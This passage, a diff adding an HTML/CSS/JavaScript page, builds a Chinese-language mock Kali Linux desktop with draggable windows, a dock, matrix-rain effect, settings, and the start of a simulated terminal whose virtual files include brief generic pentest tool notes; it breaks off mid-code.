@@ -1,0 +1,1100 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Kali Linux 网页桌面</title>
+<style>
+* { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+html, body {
+  font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'PingFang SC', 'Microsoft YaHei', 'JetBrains Mono', monospace;
+  background: #0d1117; color: #c9d1d9;
+  overflow: hidden; height: 100vh; width: 100vw;
+  font-size: 14px;
+}
+body.light-mode { background: #e8eaf0; color: #333; }
+
+/* ===== 背景 ===== */
+.bg { position: fixed; inset: 0; z-index: 0; background: radial-gradient(ellipse at 30% 20%, #1a1a3e 0%, transparent 50%), radial-gradient(ellipse at 70% 80%, #16213e 0%, transparent 50%), linear-gradient(180deg, #0d1117 0%, #161b22 100%); }
+body.light-mode .bg { background: radial-gradient(ellipse at 30% 20%, #d4d4e8 0%, transparent 50%), radial-gradient(ellipse at 70% 80%, #c8d8e8 0%, transparent 50%), linear-gradient(180deg, #e8eaf0 0%, #d0d5dd 100%); }
+#matrix { position: fixed; inset: 0; opacity: 0.05; z-index: 1; pointer-events: none; }
+
+/* ===== 顶部菜单栏 ===== */
+.topbar { position: fixed; top: 0; left: 0; right: 0; height: 34px; background: rgba(22,27,34,0.92); backdrop-filter: blur(16px); -webkit-backdrop-filter: blur(16px); z-index: 9999; display: flex; align-items: center; justify-content: space-between; padding: 0 14px; font-size: 13px; border-bottom: 1px solid rgba(255,255,255,0.06); transition: background 0.3s, transform 0.3s; }
+body.light-mode .topbar { background: rgba(240,242,248,0.92); border-bottom: 1px solid rgba(0,0,0,0.08); color: #333; }
+.topbar .left { display: flex; align-items: center; gap: 14px; }
+.topbar .left span { opacity: 0.85; cursor: default; }
+.topbar .left span:hover { opacity: 1; }
+.topbar .right { display: flex; align-items: center; gap: 12px; font-size: 12px; opacity: 0.7; }
+.topbar .tray { display: flex; gap: 8px; }
+.topbar .tray span { cursor: pointer; opacity: 0.8; font-size: 14px; }
+.topbar .tray span:hover { opacity: 1; }
+
+/* ===== 桌面图标 ===== */
+.icons { position: fixed; top: 44px; left: 12px; z-index: 10; display: flex; flex-direction: column; gap: 6px; width: 80px; transition: opacity 0.3s, transform 0.3s; }
+.icon { display: flex; flex-direction: column; align-items: center; gap: 3px; padding: 7px 3px; border-radius: 10px; cursor: pointer; user-select: none; -webkit-user-select: none; transition: background 0.15s; }
+.icon:hover, .icon:active { background: rgba(255,255,255,0.1); }
+body.light-mode .icon:hover { background: rgba(0,0,0,0.06); }
+.icon .img { width: 46px; height: 46px; border-radius: 11px; display: flex; align-items: center; justify-content: center; font-size: 22px; box-shadow: 0 3px 10px rgba(0,0,0,0.4); }
+.icon .lbl { font-size: 11px; color: #ddd; text-shadow: 0 1px 3px #000; text-align: center; }
+body.light-mode .icon .lbl { color: #333; text-shadow: none; }
+
+/* ===== Dock ===== */
+.dock { position: fixed; bottom: 10px; left: 50%; transform: translateX(-50%); display: flex; align-items: flex-end; gap: 5px; padding: 7px 12px; background: rgba(35,35,50,0.78); backdrop-filter: blur(20px); -webkit-backdrop-filter: blur(20px); border-radius: 16px; border: 1px solid rgba(255,255,255,0.08); z-index: 9998; height: 56px; transition: opacity 0.3s, transform 0.3s; }
+body.light-mode .dock { background: rgba(220,224,232,0.85); border: 1px solid rgba(0,0,0,0.1); }
+.dock-item { width: 42px; height: 42px; border-radius: 10px; display: flex; align-items: center; justify-content: center; font-size: 22px; cursor: pointer; position: relative; box-shadow: 0 2px 8px rgba(0,0,0,0.35); transition: transform 0.15s; }
+.dock-item:active { transform: scale(0.85); }
+.dock-item .tip { position: absolute; top: -26px; background: rgba(0,0,0,0.88); color: #fff; padding: 2px 8px; border-radius: 4px; font-size: 12px; white-space: nowrap; opacity: 0; pointer-events: none; transition: opacity 0.15s; }
+.dock-item:hover .tip, .dock-item:active .tip { opacity: 1; }
+
+/* 全屏模式隐藏 dock 和 icons */
+body.fs-mode .dock { opacity: 0; transform: translateX(-50%) translateY(80px); pointer-events: none; }
+body.fs-mode .icons { opacity: 0; transform: translateX(-80px); pointer-events: none; }
+body.fs-mode .topbar { transform: translateY(-100%); }
+
+/* ===== 窗口 ===== */
+.win { position: absolute; border-radius: 12px; overflow: hidden; box-shadow: 0 20px 60px rgba(0,0,0,0.55), 0 0 0 1px rgba(255,255,255,0.06); display: flex; flex-direction: column; min-width: 320px; min-height: 200px; z-index: 100; animation: pop 0.18s ease-out; }
+@keyframes pop { from { transform: scale(0.93); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+.win.maxed { top: 34px !important; left: 0 !important; width: 100vw !important; height: calc(100vh - 34px) !important; border-radius: 0; }
+
+/* 标题栏 — 唯一拖动区域 */
+.titlebar { height: 40px; display: flex; align-items: center; padding: 0 10px; gap: 6px; cursor: grab; user-select: none; -webkit-user-select: none; flex-shrink: 0; position: relative; z-index: 2; touch-action: none; background: #2d2d2d; }
+.titlebar:active { cursor: grabbing; }
+.win[data-app="editor"] .titlebar { background: #1e1e1e; }
+.win[data-app="terminal"] .titlebar { background: #2d2d2d; }
+.win[data-app="files"] .titlebar { background: #383838; }
+.win[data-app="browser"] .titlebar { background: #3a3a3a; }
+.win[data-app="calculator"] .titlebar { background: #2d2d2d; }
+.win[data-app="settings"] .titlebar { background: #2a2a2a; }
+body.light-mode .titlebar { background: #d8d8e0; color: #222; }
+
+/* 三色灯 */
+.lights { display: flex; gap: 9px; margin-right: 6px; flex-shrink: 0; }
+.light { width: 18px; height: 18px; border-radius: 50%; border: none; outline: none; cursor: pointer; position: relative; flex-shrink: 0; display: flex; align-items: center; justify-content: center; font-size: 11px; font-weight: bold; color: rgba(0,0,0,0.55); transition: filter 0.1s, transform 0.1s; box-shadow: inset 0 -2px 4px rgba(0,0,0,0.15), 0 1px 3px rgba(0,0,0,0.3); }
+.light:active { transform: scale(0.8); filter: brightness(0.7); }
+.light-close { background: #ff5f57; }
+.light-min { background: #ffbd2e; }
+.light-max { background: #28ca42; }
+.light-close::after { content: '\00D7'; }
+.light-min::after { content: '\2212'; }
+.light-max::after { content: '\002B'; }
+
+.win-title { font-size: 13px; opacity: 0.7; flex: 1; text-align: center; margin-right: 80px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+.win-body { flex: 1; overflow: hidden; display: flex; flex-direction: column; min-height: 0; }
+
+/* ===== Terminal ===== */
+.term-body { background: #0c0c0c; flex: 1; display: flex; flex-direction: column; min-height: 0; }
+.term-out { flex: 1; padding: 12px; overflow-y: auto; font-size: 14px; line-height: 1.6; color: #d4d4d4; white-space: pre-wrap; word-break: break-all; }
+.term-line { white-space: pre-wrap; word-break: break-all; }
+.term-in-row { display: flex; align-items: center; padding: 8px 12px 12px; gap: 8px; flex-shrink: 0; background: #0c0c0c; }
+.term-prompt { color: #4ec9b0; font-weight: bold; font-size: 14px; white-space: nowrap; }
+.term-input { flex: 1; background: transparent; border: none; color: #d4d4d4; font-family: inherit; font-size: 14px; outline: none; caret-color: #d4d4d4; }
+.c-ok { color: #4ec9b0; } .c-err { color: #f44747; } .c-warn { color: #ce9178; } .c-info { color: #888; } .c-blue { color: #569cd6; }
+
+/* ===== Editor ===== */
+.ed-body { background: #1e1e1e; flex: 1; display: flex; flex-direction: column; min-height: 0; }
+body.light-mode .ed-body { background: #f5f5f5; }
+.ed-tabs { display: flex; background: #1e1e1e; border-bottom: 1px solid #333; height: 32px; align-items: flex-end; flex-shrink: 0; }
+body.light-mode .ed-tabs { background: #e8e8e8; border-bottom: 1px solid #ccc; }
+.ed-tab { padding: 6px 14px; font-size: 13px; opacity: 0.5; border-top: 2px solid transparent; cursor: pointer; display: flex; align-items: center; gap: 5px; }
+.ed-tab.on { opacity: 1; border-top-color: #007acc; background: #252526; }
+body.light-mode .ed-tab.on { background: #fff; }
+.ed-main { flex: 1; display: flex; min-height: 0; }
+.ed-nums { padding: 10px 6px 10px 12px; color: #858585; font-size: 13px; line-height: 1.7; text-align: right; user-select: none; background: #1e1e1e; min-width: 46px; overflow-y: auto; }
+body.light-mode .ed-nums { background: #f5f5f5; color: #999; }
+.ed-ta { flex: 1; background: #1e1e1e; color: #d4d4d4; border: none; outline: none; font-family: 'JetBrains Mono', 'Fira Code', monospace; font-size: 13px; line-height: 1.7; padding: 10px 12px; resize: none; tab-size: 4; }
+body.light-mode .ed-ta { background: #fff; color: #333; }
+.ed-status { height: 22px; background: #007acc; display: flex; align-items: center; padding: 0 12px; font-size: 12px; gap: 14px; flex-shrink: 0; color: #fff; }
+.ed-status .right { margin-left: auto; }
+
+/* ===== File Manager ===== */
+.fm-body { flex: 1; display: flex; background: #1e1e1e; min-height: 0; }
+body.light-mode .fm-body { background: #f0f0f0; }
+.fm-side { width: 160px; background: #252526; padding: 8px 0; border-right: 1px solid #333; overflow-y: auto; flex-shrink: 0; }
+body.light-mode .fm-side { background: #e0e0e8; border-right: 1px solid #ccc; }
+.fm-nav { padding: 6px 14px; cursor: pointer; font-size: 13px; opacity: 0.6; display: flex; align-items: center; gap: 8px; }
+.fm-nav:hover { background: rgba(255,255,255,0.05); opacity: 0.9; }
+.fm-nav.on { background: rgba(0,122,204,0.2); opacity: 1; color: #4fc1ff; }
+.fm-main { flex: 1; display: flex; flex-direction: column; min-width: 0; }
+.fm-bar { display: flex; align-items: center; padding: 6px 10px; gap: 5px; background: #2d2d2d; border-bottom: 1px solid #333; flex-shrink: 0; }
+body.light-mode .fm-bar { background: #e8e8e8; border-bottom: 1px solid #ccc; }
+.fm-btn { padding: 3px 10px; font-size: 12px; border: 1px solid #444; background: #333; color: #ccc; border-radius: 4px; cursor: pointer; }
+.fm-btn:active { background: #555; }
+.fm-path { background: #2d2d2d; padding: 5px 12px; font-size: 12px; border-bottom: 1px solid #333; color: #888; font-family: monospace; flex-shrink: 0; }
+body.light-mode .fm-path { background: #e8e8e8; border-bottom: 1px solid #ccc; color: #555; }
+.fm-content { flex: 1; overflow: auto; padding: 10px; }
+.fm-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(88px, 1fr)); gap: 8px; }
+.fm-item { display: flex; flex-direction: column; align-items: center; gap: 4px; padding: 8px 4px; border-radius: 8px; cursor: pointer; text-align: center; }
+.fm-item:hover, .fm-item:active { background: rgba(255,255,255,0.08); }
+.fm-i { font-size: 32px; }
+.fm-n { font-size: 11px; color: #ccc; word-break: break-all; line-height: 1.2; }
+
+/* ===== Browser ===== */
+.br-body { flex: 1; display: flex; flex-direction: column; background: #fff; min-height: 0; }
+.br-nav { display: flex; align-items: center; padding: 6px 8px; gap: 5px; background: #f5f5f5; border-bottom: 1px solid #ddd; flex-shrink: 0; }
+.br-btn { width: 32px; height: 30px; border: 1px solid #ccc; background: #fff; border-radius: 6px; cursor: pointer; font-size: 15px; display: flex; align-items: center; justify-content: center; }
+.br-btn:active { background: #e0e0e0; }
+.br-btn:disabled { opacity: 0.3; cursor: default; }
+.br-search { display: flex; align-items: center; flex: 1; gap: 0; border: 1px solid #ccc; border-radius: 20px; overflow: hidden; height: 30px; background: #fff; }
+.br-search select { border: none; background: #eee; padding: 0 8px; height: 100%; font-size: 12px; outline: none; cursor: pointer; border-right: 1px solid #ddd; }
+.br-url { flex: 1; height: 100%; border: none; padding: 0 12px; font-size: 13px; outline: none; font-family: inherit; }
+.br-go { padding: 0 14px; height: 100%; border: none; border-left: 1px solid #ddd; background: #4285f4; color: #fff; cursor: pointer; font-size: 13px; }
+.br-go:active { background: #3a7de0; }
+.br-tabs-bar { display: flex; align-items: center; background: #e8e8e8; border-bottom: 1px solid #ddd; padding: 0 8px; height: 30px; flex-shrink: 0; gap: 4px; overflow-x: auto; }
+.br-tab { padding: 3px 12px; font-size: 12px; border-radius: 4px 4px 0 0; cursor: pointer; white-space: nowrap; max-width: 150px; overflow: hidden; text-overflow: ellipsis; display: flex; align-items: center; gap: 4px; }
+.br-tab.on { background: #fff; border: 1px solid #ddd; border-bottom: none; }
+.br-tab .x { font-size: 14px; opacity: 0.5; }
+.br-tab .x:hover { opacity: 1; color: #f00; }
+.br-newtab { width: 24px; height: 24px; border: 1px solid #ccc; background: #fff; border-radius: 50%; cursor: pointer; font-size: 14px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+.br-bookmark-bar { display: flex; align-items: center; padding: 3px 8px; gap: 6px; background: #f0f0f0; border-bottom: 1px solid #ddd; flex-shrink: 0; overflow-x: auto; font-size: 12px; }
+.br-bm { padding: 2px 8px; border-radius: 4px; cursor: pointer; white-space: nowrap; display: flex; align-items: center; gap: 3px; }
+.br-bm:hover { background: rgba(0,0,0,0.06); }
+.br-bm-add { padding: 2px 8px; border: 1px solid #ccc; border-radius: 4px; cursor: pointer; white-space: nowrap; }
+.br-status-line { padding: 2px 10px; font-size: 11px; color: #888; background: #f8f8f8; border-bottom: 1px solid #eee; flex-shrink: 0; min-height: 18px; }
+.br-frame-wrap { flex: 1; position: relative; overflow: hidden; }
+.br-frame { width: 100%; height: 100%; border: none; }
+.br-history-panel { display: none; flex-direction: column; background: #fff; flex: 1; overflow: auto; padding: 16px; }
+.br-history-panel.on { display: flex; }
+.br-history-panel h3 { font-size: 15px; margin-bottom: 10px; color: #333; }
+.br-history-item { padding: 6px 10px; border-bottom: 1px solid #eee; cursor: pointer; font-size: 13px; display: flex; align-items: center; gap: 8px; }
+.br-history-item:hover { background: #f5f5f5; }
+.br-history-item .favicon { font-size: 16px; }
+
+/* ===== Calculator ===== */
+.calc-body { background: #1e1e1e; flex: 1; padding: 12px; display: flex; flex-direction: column; gap: 10px; min-height: 0; }
+body.light-mode .calc-body { background: #f5f5f5; }
+.calc-disp { background: #0c0c0c; border: 1px solid #333; border-radius: 8px; padding: 14px; text-align: right; font-size: 28px; color: #4ec9b0; min-height: 56px; word-break: break-all; font-family: monospace; }
+body.light-mode .calc-disp { background: #fff; color: #333; border-color: #ccc; }
+.calc-btns { display: grid; grid-template-columns: repeat(4, 1fr); gap: 6px; flex: 1; }
+.calc-b { border: 1px solid #333; background: #2d2d2d; color: #d4d4d4; border-radius: 8px; font-size: 17px; cursor: pointer; font-family: inherit; }
+body.light-mode .calc-b { background: #e0e0e8; color: #333; border-color: #ccc; }
+.calc-b:active { background: #555; }
+body.light-mode .calc-b:active { background: #ccc; }
+.calc-b.op { background: #1a3a4a; color: #4fc1ff; }
+body.light-mode .calc-b.op { background: #d0e8ff; color: #0066cc; }
+.calc-b.eq { background: #005a9e; color: #fff; grid-column: span 2; }
+.calc-b.zero { grid-column: span 2; }
+
+/* ===== Settings ===== */
+.set-body { flex: 1; background: #1e1e1e; padding: 20px; overflow-y: auto; min-height: 0; }
+body.light-mode .set-body { background: #f5f5f5; }
+.set-sec { margin-bottom: 22px; }
+.set-sec h3 { font-size: 14px; margin-bottom: 8px; color: #4fc1ff; padding-bottom: 4px; border-bottom: 1px solid #333; }
+body.light-mode .set-sec h3 { color: #0066cc; border-bottom-color: #ccc; }
+.set-row { display: flex; align-items: center; justify-content: space-between; padding: 10px 0; border-bottom: 1px solid #2a2a2a; }
+body.light-mode .set-row { border-bottom-color: #e0e0e0; }
+.set-lbl { font-size: 13px; color: #bbb; }
+body.light-mode .set-lbl { color: #444; }
+.set-desc { font-size: 11px; color: #666; margin-top: 2px; padding-left: 0; }
+.set-val { font-size: 12px; color: #888; }
+body.light-mode .set-val { color: #555; }
+.toggle { width: 42px; height: 22px; background: #444; border-radius: 11px; cursor: pointer; position: relative; transition: background 0.25s; flex-shrink: 0; border: none; outline: none; -webkit-appearance: none; appearance: none; }
+.toggle.on { background: #28ca42; }
+.toggle::after { content: ''; position: absolute; width: 16px; height: 16px; background: #fff; border-radius: 50%; top: 3px; left: 3px; transition: transform 0.25s; box-shadow: 0 1px 3px rgba(0,0,0,0.3); }
+.toggle.on::after { transform: translateX(20px); }
+
+.slider-row { display: flex; align-items: center; gap: 12px; padding: 10px 0; border-bottom: 1px solid #2a2a2a; }
+body.light-mode .slider-row { border-bottom-color: #e0e0e0; }
+.slider-lbl { font-size: 13px; color: #bbb; min-width: 80px; }
+body.light-mode .slider-lbl { color: #444; }
+.slider { flex: 1; -webkit-appearance: none; appearance: none; height: 4px; border-radius: 2px; background: #444; outline: none; }
+body.light-mode .slider { background: #ccc; }
+.slider::-webkit-slider-thumb { -webkit-appearance: none; width: 16px; height: 16px; border-radius: 50%; background: #4fc1ff; cursor: pointer; }
+.slider-val { font-size: 12px; color: #888; min-width: 36px; text-align: right; }
+body.light-mode .slider-val { color: #555; }
+
+.sel { background: #2d2d2d; color: #d4d4d4; border: 1px solid #444; border-radius: 6px; padding: 4px 10px; font-size: 13px; outline: none; cursor: pointer; font-family: inherit; }
+body.light-mode .sel { background: #fff; color: #333; border-color: #ccc; }
+
+/* ===== Toast ===== */
+.toast { position: fixed; top: 42px; left: 50%; transform: translateX(-50%) translateY(-20px); background: rgba(40,40,55,0.95); color: #fff; padding: 8px 18px; border-radius: 8px; font-size: 13px; z-index: 99999; opacity: 0; transition: opacity 0.3s, transform 0.3s; pointer-events: none; }
+.toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+/* ===== Modal ===== */
+.modal-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.6); z-index: 99990; display: flex; align-items: center; justify-content: center; opacity: 0; pointer-events: none; transition: opacity 0.2s; }
+.modal-overlay.show { opacity: 1; pointer-events: auto; }
+.modal { background: #1e1e1e; border-radius: 12px; border: 1px solid #333; width: 90%; max-width: 520px; max-height: 70vh; display: flex; flex-direction: column; overflow: hidden; }
+.modal-header { display: flex; align-items: center; justify-content: space-between; padding: 10px 14px; background: #2a2a2a; border-bottom: 1px solid #333; }
+.modal-title { font-size: 14px; font-weight: bold; color: #4fc1ff; }
+.modal-close { background: none; border: none; color: #888; font-size: 22px; cursor: pointer; padding: 0 4px; }
+.modal-body { flex: 1; padding: 14px; overflow-y: auto; font-size: 13px; line-height: 1.6; color: #d4d4d4; white-space: pre-wrap; word-break: break-all; font-family: 'JetBrains Mono', monospace; }
+
+/* ===== 滚动条 ===== */
+::-webkit-scrollbar { width: 6px; height: 6px; }
+::-webkit-scrollbar-track { background: transparent; }
+::-webkit-scrollbar-thumb { background: #555; border-radius: 3px; }
+::-webkit-scrollbar-thumb:hover { background: #777; }
+
+/* ===== 移动端适配 ===== */
+@media (max-width: 768px) {
+  .icons { width: 62px; top: 38px; }
+  .icon .img { width: 36px; height: 36px; font-size: 18px; }
+  .icon .lbl { font-size: 10px; }
+  .topbar .left span:not(:first-child):not(:nth-child(2)) { display: none; }
+  .dock { height: 50px; padding: 5px 8px; }
+  .dock-item { width: 38px; height: 38px; font-size: 20px; }
+  .light { width: 16px; height: 16px; font-size: 10px; }
+  .titlebar { height: 42px; }
+  .set-body { padding: 14px; }
+  .fm-side { width: 120px; }
+}
+</style>
+</head>
+<body>
+
+<div class="bg"></div>
+<canvas id="matrix"></canvas>
+
+<!-- 桌面图标 -->
+<div class="icons" id="desktop-icons">
+  <div class="icon" onclick="openApp('terminal')">
+    <div class="img" style="background:linear-gradient(135deg,#3a3a3a,#1a1a1a);">💻</div>
+    <span class="lbl">终端</span>
+  </div>
+  <div class="icon" onclick="openApp('editor')">
+    <div class="img" style="background:linear-gradient(135deg,#1e3a5f,#1a2a3a);">📝</div>
+    <span class="lbl">代码编辑</span>
+  </div>
+  <div class="icon" onclick="openApp('files')">
+    <div class="img" style="background:linear-gradient(135deg,#5a4028,#3a2818);">📁</div>
+    <span class="lbl">文件管理</span>
+  </div>
+  <div class="icon" onclick="openApp('browser')">
+    <div class="img" style="background:linear-gradient(135deg,#4285f4,#34a853);">🌐</div>
+    <span class="lbl">浏览器</span>
+  </div>
+  <div class="icon" onclick="openApp('calculator')">
+    <div class="img" style="background:linear-gradient(135deg,#555,#333);">🧮</div>
+    <span class="lbl">计算器</span>
+  </div>
+  <div class="icon" onclick="openApp('settings')">
+    <div class="img" style="background:linear-gradient(135deg,#666,#444);">⚙️</div>
+    <span class="lbl">系统设置</span>
+  </div>
+</div>
+
+<!-- 顶部菜单栏 -->
+<div class="topbar" id="topbar">
+  <div class="left">
+    <span>🐉</span>
+    <span>Kali</span>
+    <span>文件</span>
+    <span>编辑</span>
+    <span>视图</span>
+    <span>工具</span>
+    <span>终端</span>
+    <span>帮助</span>
+  </div>
+  <div class="right">
+    <div class="tray">
+      <span id="tray-wifi" title="网络">📶</span>
+      <span id="tray-vpn" title="VPN" style="opacity:0.3;">🔒</span>
+      <span title="音量">🔊</span>
+    </div>
+    <span id="clock"></span>
+  </div>
+</div>
+
+<!-- Dock -->
+<div class="dock" id="dock">
+  <div class="dock-item" onclick="openApp('terminal')"><span class="tip">终端</span>💻</div>
+  <div class="dock-item" onclick="openApp('editor')"><span class="tip">代码编辑</span>📝</div>
+  <div class="dock-item" onclick="openApp('files')"><span class="tip">文件管理</span>📁</div>
+  <div class="dock-item" onclick="openApp('browser')"><span class="tip">浏览器</span>🌐</div>
+  <div class="dock-item" onclick="openApp('calculator')"><span class="tip">计算器</span>🧮</div>
+  <div class="dock-item" onclick="openApp('settings')"><span class="tip">系统设置</span>⚙️</div>
+</div>
+
+<!-- Toast -->
+<div class="toast" id="toast"></div>
+
+<!-- 文件预览弹窗 -->
+<div class="modal-overlay" id="modal-overlay" onclick="closeModal(event)">
+  <div class="modal" onclick="event.stopPropagation()">
+    <div class="modal-header">
+      <span class="modal-title" id="modal-title">文件预览</span>
+      <button class="modal-close" onclick="closeModal()">×</button>
+    </div>
+    <div class="modal-body" id="modal-body"></div>
+  </div>
+</div>
+
+<script>
+'use strict';
+
+// ============================================================
+//  全局状态
+// ============================================================
+var SETTINGS = {
+  darkMode: true, matrixRain: true, blurEffects: true,
+  firewall: true, vpn: false, proxy: false,
+  fontSize: 14, language: 'zh-CN'
+};
+var STORAGE_KEY = 'kali-desktop-v2';
+var HISTORY_KEY = 'kali-browser-history';
+var BOOKMARK_KEY = 'kali-browser-bookmarks';
+
+// ============================================================
+//  持久化
+// ============================================================
+function loadAll() {
+  try {
+    var s = localStorage.getItem(STORAGE_KEY);
+    if (s) { var p = JSON.parse(s); for (var k in p) SETTINGS[k] = p[k]; }
+  } catch(e) {}
+  applySettings();
+}
+function saveSettings() {
+  try { localStorage.setItem(STORAGE_KEY, JSON.stringify(SETTINGS)); } catch(e) {}
+}
+function applySettings() {
+  document.body.classList.toggle('light-mode', !SETTINGS.darkMode);
+  var mc = document.getElementById('matrix');
+  if (mc) mc.style.display = SETTINGS.matrixRain ? 'block' : 'none';
+  var blur = SETTINGS.blurEffects ? 'blur(20px)' : 'none';
+  var els = document.querySelectorAll('.dock, .topbar');
+  for (var i = 0; i < els.length; i++) { els[i].style.backdropFilter = blur; els[i].style.webkitBackdropFilter = blur; }
+  document.documentElement.style.fontSize = SETTINGS.fontSize + 'px';
+  var vpnI = document.getElementById('tray-vpn');
+  if (vpnI) vpnI.style.opacity = SETTINGS.vpn ? '1' : '0.3';
+}
+
+function toast(msg) {
+  var t = document.getElementById('toast');
+  t.textContent = msg; t.classList.add('show');
+  clearTimeout(toast._t); toast._t = setTimeout(function(){ t.classList.remove('show'); }, 2000);
+}
+
+// ============================================================
+//  时钟
+// ============================================================
+function tick() {
+  var d = new Date();
+  var el = document.getElementById('clock');
+  if (el) el.textContent = d.toLocaleDateString('zh-CN') + ' ' + d.toLocaleTimeString('zh-CN',{hour12:false});
+}
+tick(); setInterval(tick, 1000);
+
+// ============================================================
+//  Matrix 雨
+// ============================================================
+var mc = document.getElementById('matrix');
+var mctx = mc.getContext('2d');
+function resizeM() { mc.width = window.innerWidth; mc.height = window.innerHeight; }
+resizeM(); window.addEventListener('resize', resizeM);
+var mchars = '01アイウエオカキクケコサシスセソタチツテト'.split('');
+var ms = 14, mcols = Math.floor(mc.width/ms), mdrops = [];
+for (var i=0;i<mcols;i++) mdrops.push(Math.random()*-100);
+function drawM() {
+  mctx.fillStyle = 'rgba(0,0,0,0.06)'; mctx.fillRect(0,0,mc.width,mc.height);
+  mctx.fillStyle = SETTINGS.darkMode?'#0f0':'#2a8'; mctx.font = ms+'px monospace';
+  for (var i=0;i<mdrops.length;i++) {
+    mctx.fillText(mchars[~~(Math.random()*mchars.length)], i*ms, mdrops[i]*ms);
+    if (mdrops[i]*ms>mc.height && Math.random()>0.975) mdrops[i]=0;
+    mdrops[i]++;
+  }
+}
+setInterval(drawM, 50);
+window.addEventListener('resize', function(){ mcols=Math.floor(mc.width/ms); mdrops=[]; for(var i=0;i<mcols;i++) mdrops.push(0); });
+
+// ============================================================
+//  窗口管理
+// ============================================================
+var zTop = 100, wins = {}, dragState = null;
+function bringToFront(w) { zTop++; w.style.zIndex = zTop; }
+
+function closeWin(id) {
+  var w = document.getElementById(id);
+  if (w) { w.parentNode.removeChild(w); delete wins[id]; checkFullscreen(); toast('已关闭'); }
+}
+function minWin(id) {
+  var w = document.getElementById(id);
+  if (w) { w.style.display = 'none'; checkFullscreen(); }
+}
+function maxWin(id) {
+  var w = document.getElementById(id);
+  if (!w) return;
+  if (w.classList.contains('maxed')) {
+    w.classList.remove('maxed');
+    if (w.dataset.x) { w.style.left=w.dataset.x+'px'; w.style.top=w.dataset.y+'px'; w.style.width=w.dataset.w+'px'; w.style.height=w.dataset.h+'px'; }
+  } else {
+    w.dataset.x=w.offsetLeft; w.dataset.y=w.offsetTop; w.dataset.w=w.offsetWidth; w.dataset.h=w.offsetHeight;
+    w.classList.add('maxed');
+  }
+  checkFullscreen();
+}
+
+function checkFullscreen() {
+  // 是否有窗口处于最大化状态
+  var anyMax = false;
+  for (var id in wins) {
+    var w = document.getElementById(id);
+    if (w && w.classList.contains('maxed') && w.style.display !== 'none') { anyMax = true; break; }
+  }
+  document.body.classList.toggle('fs-mode', anyMax);
+}
+
+function createWin(id, title, bodyHtml, x, y, w, h, app) {
+  if (wins[id] && document.getElementById(id)) {
+    var old = document.getElementById(id);
+    bringToFront(old); old.style.display = 'flex';
+    checkFullscreen();
+    return old;
+  }
+  var win = document.createElement('div');
+  win.id = id; win.className = 'win';
+  win.setAttribute('data-app', app||'');
+  win.style.left=x+'px'; win.style.top=y+'px';
+  win.style.width=w+'px'; win.style.height=h+'px';
+  win.innerHTML =
+    '<div class="titlebar">' +
+      '<div class="lights">' +
+        '<button class="light light-close" onclick="closeWin(\''+id+'\')" aria-label="关闭"></button>' +
+        '<button class="light light-min" onclick="minWin(\''+id+'\')" aria-label="最小化"></button>' +
+        '<button class="light light-max" onclick="maxWin(\''+id+'\')" aria-label="最大化"></button>' +
+      '</div>' +
+      '<span class="win-title">'+title+'</span>' +
+    '</div>' +
+    '<div class="win-body">'+bodyHtml+'</div>';
+  document.body.appendChild(win);
+  bringToFront(win); wins[id] = win;
+  checkFullscreen();
+  return win;
+}
+
+// ===== 拖动（仅标题栏）=====
+function getPt(e) {
+  if (e.touches && e.touches[0]) return {x:e.touches[0].clientX, y:e.touches[0].clientY};
+  if (e.changedTouches && e.changedTouches[0]) return {x:e.changedTouches[0].clientX, y:e.changedTouches[0].clientY};
+  return {x:e.clientX, y:e.clientY};
+}
+
+document.addEventListener('mousedown', function(e) {
+  var tb = e.target.closest('.titlebar');
+  if (!tb) return;
+  var win = tb.parentElement;
+  if (e.target.classList.contains('light')) return;
+  if (e.button !== 0) return;
+  var p = getPt(e);
+  dragState = {win:win, sx:p.x, sy:p.y, ox:win.offsetLeft, oy:win.offsetTop};
+  bringToFront(win); win.style.opacity='0.92';
+  e.preventDefault();
+}, {passive:false});
+
+document.addEventListener('touchstart', function(e) {
+  var tb = e.target.closest('.titlebar');
+  if (!tb) return;
+  var win = tb.parentElement;
+  if (e.target.classList.contains('light')) return;
+  var p = getPt(e);
+  dragState = {win:win, sx:p.x, sy:p.y, ox:win.offsetLeft, oy:win.offsetTop};
+  bringToFront(win); win.style.opacity='0.92';
+  e.preventDefault();
+}, {passive:false});
+
+function onMove(e, t) {
+  if (!dragState) return;
+  var nx = dragState.ox + t.clientX - dragState.sx;
+  var ny = dragState.oy + t.clientY - dragState.sy;
+  nx = Math.max(-dragState.win.offsetWidth+60, Math.min(nx, window.innerWidth-60));
+  ny = Math.max(34, Math.min(ny, window.innerHeight-40));
+  dragState.win.style.left=nx+'px'; dragState.win.style.top=ny+'px';
+}
+document.addEventListener('mousemove', function(e){ if(dragState){ onMove(e,e); } }, {passive:false});
+document.addEventListener('touchmove', function(e){ if(dragState){ onMove(e,e.touches[0]); e.preventDefault(); } }, {passive:false});
+function onEnd() { if(dragState){ dragState.win.style.opacity='1'; dragState=null; } }
+document.addEventListener('mouseup', onEnd);
+document.addEventListener('touchend', onEnd);
+document.addEventListener('touchcancel', onEnd);
+
+// ============================================================
+//  Terminal
+// ============================================================
+function initTerm(win) {
+  var out = win.querySelector('.term-out');
+  var input = win.querySelector('.term-input');
+  var hist = []; var hIdx = -1; var cwd = '/home/kali';
+
+  // 虚拟文件系统
+  var root = {
+    home: { kali: {
+      'readme.txt': '欢迎使用 Kali Linux 网页桌面！\n\n这是一个完全在浏览器中运行的模拟桌面环境。\n所有工具都是真实可交互的。\n\n试试这些命令：\n  ls, cd, cat, echo, mkdir\n  python, ping, curl, grep\n  ifconfig, netstat, whoami',
+      'notes.md': '# 渗透测试笔记\n\n## 信息收集\n- nmap -sV target.com\n- whatweb target.com\n- theharvester -d domain.com\n\n## 漏洞利用\n- burpsuite 拦截\n- sqlmap 自动化SQLi\n- metasploit 框架',
+      'todo.txt': '1. apt update && apt upgrade\n2. 检查防火墙规则\n3. 扫描内网存活主机\n4. 审查SSH配置\n5. 备份重要数据',
+      projects: {
